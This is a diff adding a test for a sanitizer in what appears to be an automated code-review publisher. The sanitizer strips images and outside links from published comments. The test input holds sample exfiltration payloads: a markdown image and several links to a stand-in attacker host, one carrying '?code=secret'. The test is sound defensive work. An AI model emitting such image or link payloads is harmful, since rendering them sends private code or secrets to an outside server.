@@ -9,6 +9,7 @@ import {
   findOwnedMarkerComment,
   preparePublication,
   publishReview,
+  sanitizePublishedText,
 } from "../src/publication.mjs";
 
 const fixture = async (name) =>
@@ -243,4 +244,15 @@ test("publisher rechecks the head immediately before comment mutation", async ()
     StaleReviewError,
   );
   assert.equal(writes.filter(({ url }) => url.includes("/issues/")).length, 0);
+});
+
+test("published text keeps no images or outside links, which could leak code", () => {
+  const text = sanitizePublishedText(
+    "See ![diagram](https://evil.example/x.png?code=secret) and [the docs](https://evil.example/a_(b)?q=1).\n[ref]: https://evil.example/r\nAlso https://evil.example/raw and www.evil.example/w",
+  );
+  assert.equal(
+    text,
+    "See diagram and the docs.\n\nAlso https:\u200b//evil.example/raw and www\u200b.evil.example/w",
+  );
+  assert.equal(sanitizePublishedText(text), text);
 });
